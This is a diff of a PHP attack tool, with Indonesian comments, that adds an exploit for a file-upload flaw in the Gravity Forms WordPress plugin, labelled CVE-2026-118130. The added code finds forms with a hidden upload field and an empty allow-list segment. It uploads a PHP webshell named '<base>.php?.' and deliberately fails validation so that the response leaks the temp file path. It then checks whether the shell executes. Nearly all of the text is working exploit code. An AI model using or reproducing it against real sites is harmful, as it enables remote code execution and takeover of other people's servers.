@@ -123,8 +123,30 @@ function gf_state_hash($stateValue) {
 }
 
 /**
+ * Parse teks rules field File Upload GF ("Accepted file types: jpg, , Max. file size: 40 MB.").
+ * Return ['allowed' => [ext...], 'empty_segment' => bool].
+ * empty_segment = true kalau allow-list punya segmen kosong (mis. allowedExtensions "jpg," -> render "jpg, ,")
+ * = precondition CVE-2026-118130 (GF <= 3.2.1; 3.2.2+ clean_extensions() buang segmen kosong).
+ */
+function gf_rules_parse($text) {
+    $text = trim(html_entity_decode((string) $text, ENT_QUOTES, 'UTF-8'));
+    $allowed = []; $empty = false;
+    if ($text !== '' && preg_match('/Accepted file types:\s*([^<]*?)(?:,\s*Max\.\s*(?:file size|files)\b|\.\s*$|\s*$)/i', $text, $m)) {
+        foreach (explode(',', $m[1]) as $t) {
+            $t = strtolower(trim($t));
+            if ($t === '') { $empty = true; continue; }
+            if (!preg_match('/^[a-z0-9]{1,9}$/', $t)) continue;
+            if (in_array($t, ['max', 'min', 'file', 'files', 'size', 'mb', 'kb', 'gb', 'or', 'and'], true)) continue;
+            if (!in_array($t, $allowed, true)) $allowed[] = $t;
+        }
+    }
+    return ['allowed' => $allowed, 'empty_segment' => $empty];
+}
+
+/**
  * Parse form Gravity Forms + field File Upload dari HTML satu halaman.
- * Return list config: [page, form_id, action, field_id, hidden, values, settings, dir_hash, rules_allowed].
+ * Return list config: [page, form_id, action, field_id, hidden, values, settings, dir_hash, rules_allowed,
+ *                      post_image_field, empty_segment, field_hidden].
  */
 function gf_parse_forms($html, $pageUrl) {
     $out = [];
@@ -181,17 +203,25 @@ function gf_parse_forms($html, $pageUrl) {
         if ($fileField === 0 && $postImageField === 0) continue; // form tanpa File Upload / post_image field
 
         // hidden + isian required
-        $hidden = []; $values = []; $rulesAllowed = null;
-        if (preg_match('/Accepted file types:\s*([^<]+)/i', $inner, $rm)) {
-            $toks = array_map('trim', explode(',', $rm[1]));
-            $clean = [];
-            foreach ($toks as $t) {
-                $t = strtolower(preg_replace('/[^A-Za-z0-9].*$/', '', $t));
-                if ($t === '' || !preg_match('/^[a-z0-9]{1,9}$/', $t)) continue;
-                if (in_array($t, ['max', 'min', 'file', 'files', 'size', 'mb', 'kb', 'gb', 'or', 'and'], true)) continue;
-                $clean[] = $t;
-            }
-            if ($clean !== []) $rulesAllowed = $clean;
+        $hidden = []; $values = []; $rulesAllowed = null; $emptySegment = false; $fieldHidden = false;
+        $rulesId = $fileField > 0 ? $fileField : $postImageField;
+        $rulesRaw = '';
+        if ($rulesId > 0 && preg_match('/<span\b[^>]*\bid=(["\'])gfield_upload_rules_' . preg_quote($formId, '/') . '_' . (int) $rulesId . '\1[^>]*>([^<]*)<\/span>/i', $inner, $rm)) {
+            $rulesRaw = $rm[2];
+        } elseif (preg_match('/Accepted file types:\s*[^<]+/i', $inner, $rm)) {
+            $rulesRaw = $rm[0];
+        }
+        if ($rulesRaw !== '') {
+            $rp = gf_rules_parse($rulesRaw);
+            if ($rp['allowed'] !== []) $rulesAllowed = $rp['allowed'];
+            $emptySegment = $rp['empty_segment'];
+        }
+        // field fileupload hidden? wrapper <div id="field_<form>_<fid>" class="gfield ... gfield_visibility_hidden">
+        // (hidden = validasi field di-skip GFFormDisplay::is_field_validation_supported, upload_submission_tmp_files tetep jalan)
+        $hidId = $fileField > 0 ? $fileField : $postImageField;
+        if ($hidId > 0 && preg_match('/<div\b[^>]*\bid=(["\'])field_' . preg_quote($formId, '/') . '_' . (int) $hidId . '\1[^>]*>/i', $inner, $fdiv)) {
+            $fcls = (string) bbhx_attr($fdiv[0], 'class', '');
+            if (preg_match('/\bgfield_visibility_hidden\b/i', $fcls)) $fieldHidden = true;
         }
         if (preg_match_all('/<(input|textarea|select)\b[^>]*>/i', $inner, $sm2, PREG_SET_ORDER)) {
             foreach ($sm2 as $t) {
@@ -242,6 +272,8 @@ function gf_parse_forms($html, $pageUrl) {
             'dir_hash' => gf_state_hash($hidden['state_' . $formId] ?? ''),
             'rules_allowed' => $rulesAllowed,
             'post_image_field' => $postImageField,
+            'empty_segment' => $emptySegment,
+            'field_hidden' => $fieldHidden,
         ];
     }
     return $out;
@@ -692,5 +724,164 @@ function gf_try_copy_post_image(Http $h, $shellName, array $opts, $uploadsUrl, $
         . 'Kemungkinan: post_image field dibatasi ekstensi (allowedExtensions), required field gak terisi, '
         . 'form requires login, atau mimes/finfo site nolak ekstensi payload');
     record('gravityforms_cpi', ['shell' => null, 'attempts' => $attempts, 'reason' => $reason]);
+    return null;
+}
+
+// ================================================================== CVE-2026-118130 (upload_tmp_file)
+//
+// Rantai (semua diverifikasi live di lab GF 3.2.1 + WP 7.2; 3.2.2 menolak):
+//   1. Precondition: field File Upload ber-visibility "hidden" (class gfield_visibility_hidden di wrapper
+//      div#field_<form>_<fid>). GFFormDisplay::is_field_validation_supported() = false buat field hidden ->
+//      validate() di-skip -> failed_validation tetap false -> upload_submission_tmp_files() tetep jalan.
+//   2. Precondition: allowedExtensions punya segmen kosong (mis. "jpg,"). get_clean_allowed_extensions() di
+//      3.2.1 masih ngembaliin ['jpg',''] -> render "Accepted file types: jpg, , Max. file size: ...".
+//      match_file_extension() non-strict + segmen kosong = semua nama lolos allow-list; deny-list cuma
+//      ngecek nama MENTAH.
+//   3. Nama file mentah "<base>.php?." (atau "<base>.php."): pathinfo(..., EXTENSION) = '' -> lolos deny-list
+//      (gak ada substring ".php." / ext terlarang) DAN allow-list; sanitize_file_name() -> "<base>.php";
+//      get_tmp_file_details() ambil extension dari nama canonical -> tmp filename berakhiran ".php".
+//      upload_tmp_file() 3.2.1 nulis ke gravity_forms/<form>-<wp_hash(form)>/tmp/ -> .php DIEKSEKUSI.
+//   4. URL tmp: temp_filename dibocorin hidden input gform_uploaded_files di response re-render (validasi
+//      gagal karena required field sengaja dikosongkan); dir hash dari state_<form> (wp_hash(form_id)).
+//   5. 3.2.2 (fix sebenarnya; advisory Wordfence nyebut 3.2.3): clean_extensions() buang segmen kosong +
+//      validasi ekstensi di write boundary (nama mentah + canonical) -> segmen kosong gak ke-render,
+//      vektor gak kena. Modul ini cuma nyoba kalau segmen kosong MASIH ke-render di halaman.
+
+/** Parse hidden input gform_uploaded_files dari response re-render GF (validasi gagal).
+ *  Return ['input_<fid>' => [ ['uploaded_filename'=>..., 'temp_filename'=>...], ... ]] atau []. Pure (buat selftest). */
+function gf_parse_uploaded_files($html) {
+    $html = (string) $html;
+    if (!preg_match('/<input\b[^>]*\bname=(["\'])gform_uploaded_files\1[^>]*>/i', $html, $m)) return [];
+    $val = (string) bbhx_attr($m[0], 'value', '');
+    if ($val === '') return [];
+    $j = json_decode($val, true);
+    if (!is_array($j)) $j = json_decode(html_entity_decode($val, ENT_QUOTES, 'UTF-8'), true);
+    if (!is_array($j)) return [];
+    $out = [];
+    foreach ($j as $inp => $files) {
+        if (!is_array($files)) continue;
+        foreach ($files as $f) {
+            if (!is_array($f)) continue;
+            $tf = isset($f['temp_filename']) ? (string) $f['temp_filename'] : '';
+            if ($tf === '') continue;
+            $out[(string) $inp][] = [
+                'uploaded_filename' => isset($f['uploaded_filename']) ? (string) $f['uploaded_filename'] : '',
+                'temp_filename' => $tf,
+            ];
+        }
+    }
+    return $out;
+}
+
+/** URL tmp file GF: <uploads>/gravity_forms/<form_id>-<wp_hash(form_id)>/tmp/<temp_filename>. Pure (buat selftest). */
+function gf_tmp_landing_url($uploadsUrl, array $cfg, $tempFilename) {
+    $tf = (string) $tempFilename;
+    if ($tf === '' || !preg_match('/^[A-Za-z0-9._-]+$/', $tf)) return '';
+    $formId = (string) ($cfg['form_id'] ?? '');
+    $hash = (string) ($cfg['dir_hash'] ?? '');
+    if (!ctype_digit($formId) || !preg_match('/^[a-f0-9]{16,}$/i', $hash)) return '';
+    return rtrim((string) $uploadsUrl, '/') . '/gravity_forms/' . $formId . '-' . $hash . '/tmp/' . $tf;
+}
+
+/**
+ * Vektor CVE-2026-118130 (upload_tmp_file). Return URL shell (tmp) atau null.
+ * Cari form GF dgn field File Upload hidden + allow-list segmen kosong, POST sync multipart nama mentah
+ * "<base>.php?." + required field dikosongkan -> response re-render bocorin temp_filename -> probe URL tmp.
+ */
+function gf_try_upload_tmp_file(Http $h, $shellName, array $opts, $uploadsUrl, $knownPatched = false, $version = null) {
+    if (!class_exists('CURLFile')) { warn('gravityforms tmp: butuh CURLFile'); return null; }
+    $baseName = preg_replace('/[^A-Za-z0-9._-]/', '', (string) pathinfo((string) $shellName, PATHINFO_FILENAME));
+    if ($baseName === '' || $baseName === '.') $baseName = 'bbhx';
+    if ($knownPatched) {
+        dim('catatan: gravityforms ' . $version . ' > 3.2.1 (3.2.2 = clean_extensions() buang segmen kosong + validasi '
+            . 'ekstensi di write boundary) — vektor upload_tmp_file cuma dicoba kalau segmen kosong masih ke-render');
+    }
+
+    $pages = bbhx_page_urls($h);
+    dbg('gravityforms tmp: ' . count($pages) . ' halaman kandidat');
+    $cfgs = []; $seen = []; $sawEmpty = false;
+    foreach ($pages as $pu) {
+        if (count($cfgs) >= 3) break;
+        $r = bbhx_fetch_page($h, $pu);
+        if ($r['code'] !== 200) continue;
+        if (stripos($r['body'], 'gform') === false && stripos($r['body'], 'gravityform') === false) continue;
+        foreach (gf_parse_forms($r['body'], $pu) as $c) {
+            if (empty($c['empty_segment']) || (int) $c['field_id'] <= 0) continue;
+            if ($c['dir_hash'] === '') continue; // butuh wp_hash(form_id) dari state_<form>
+            $sawEmpty = true;
+            if (empty($c['field_hidden'])) continue; // field visible: validate() jalan -> is_invalid_file nolak
+            if (isset($seen[$c['form_id']])) continue;
+            $seen[$c['form_id']] = true;
+            $cfgs[] = $c;
+            if (count($cfgs) >= 3) break;
+        }
+    }
+    if (!$cfgs) {
+        if ($sawEmpty) dim('gravityforms tmp: ada form dgn allow-list segmen kosong tapi field fileupload-nya visible (bukan hidden) — validasi gak di-skip, vektor gak dicoba');
+        else dbg('gravityforms tmp: gak ada form dgn allow-list segmen kosong + field hidden (3.2.2+ buang segmen kosong)');
+        record('gravityforms_tmp', ['shell' => null, 'reason' => $sawEmpty ? 'field fileupload visible (bukan hidden)' : 'gak ada form dgn allow-list segmen kosong + field hidden']);
+        return null;
+    }
+
+    $rawName = $baseName . '.php?.';
+    $payload = gf_payload_file(shell_code());
+    $attempts = 0; $landed = []; $reason = '';
+    foreach ($cfgs as $c) {
+        $fid = (int) $c['field_id'];
+        info('coba form GF upload_tmp_file: form_id=' . $c['form_id'] . ' field input_' . $fid
+            . ' (hidden, allow-list segmen kosong: ' . json_encode($c['rules_allowed']) . ')'
+            . ' dir=<hash ' . substr($c['dir_hash'], 0, 8) . '...>');
+        $file = new CURLFile($payload, 'application/x-php', $rawName);
+        // hidden inputs halaman + override target/source; required field SENGAJA gak dikirim
+        // (validasi gagal -> form dirender ulang + hidden gform_uploaded_files bocorin temp_filename)
+        $post = ['gform_submit' => $c['form_id'], 'is_submit_' . $c['form_id'] => '1'];
+        foreach ($c['hidden'] as $k => $v) $post[$k] = $v;
+        $post['gform_target_page_number_' . $c['form_id']] = '0';
+        $post['gform_source_page_number_' . $c['form_id']] = '1';
+        $post['input_' . $fid] = $file;
+        $resp = $h->request($c['action'], $post);
+        $attempts++;
+        if ($resp['code'] !== 200) {
+            $reason = 'form ' . $c['form_id'] . ': HTTP ' . $resp['code'];
+            dbg('gf tmp: ' . $reason);
+            continue;
+        }
+        $uploaded = gf_parse_uploaded_files($resp['body']);
+        $files = $uploaded['input_' . $fid] ?? [];
+        if (!$files) {
+            $reason = 'form ' . $c['form_id'] . ': gform_uploaded_files gak ada di response (upload ditolak / field visible / versi 3.2.2+)';
+            dbg('gf tmp: ' . $reason);
+            continue;
+        }
+        foreach ($files as $fi) {
+            $tf = $fi['temp_filename']; $uf = $fi['uploaded_filename'];
+            $cu = gf_tmp_landing_url($uploadsUrl, $c, $tf);
+            if ($cu === '') { $reason = 'temp_filename gak valid: ' . $tf; continue; }
+            info('gf tmp ok: uploaded_filename=' . $uf . ' temp_filename=' . $tf);
+            $p = verify_shell_probe($h, $cu);
+            $rv = $h->request($p['url']);
+            if ($rv['code'] === 200 && has($rv['body'], $p['token'])) {
+                ok('gravityforms: upload_tmp_file -> ' . $rawName . ' (canonical ' . $uf . ') mendarat di tmp + DIEKSEKUSI -> ' . $cu);
+                record('gravityforms_tmp', ['form' => $c['form_id'], 'field' => $fid, 'name' => $uf, 'temp' => $tf, 'shell' => $cu, 'mode' => 'upload_tmp_file']);
+                return $cu;
+            }
+            if ($rv['code'] === 200 && (has($rv['body'], 'bbhx webshell') || has($rv['body'], 'BBHX_KEY'))) {
+                $landed[] = $cu;
+            } else {
+                dbg('gf tmp probe ' . $cu . ': HTTP ' . $rv['code'] . ' (bukan eksekusi)');
+            }
+        }
+    }
+    if ($landed !== []) {
+        $u = $landed[0];
+        warn('gravityforms tmp: file .php MENDARAT di tmp tapi TIDAK dieksekusi: ' . $u);
+        dim('kemungkinan server nge-blok PHP di uploads (Apache .htaccess gravity_forms / nginx location) — file tetap ada');
+        record('gravityforms_tmp', ['shell' => null, 'landed' => $landed, 'attempts' => $attempts]);
+        return null;
+    }
+    if ($reason !== '') dim('gravityforms tmp: ' . $reason);
+    warn('gravityforms tmp: ' . $attempts . ' percobaan, file .php gak mendarat/dieksekusi. Kemungkinan: ekstensi/segmen '
+        . 'kosong udah dibersihin (3.2.2+), upload ditolak, atau form gak punya field lain buat gagalin validasi');
+    record('gravityforms_tmp', ['shell' => null, 'attempts' => $attempts, 'reason' => $reason]);
     return null;
 }
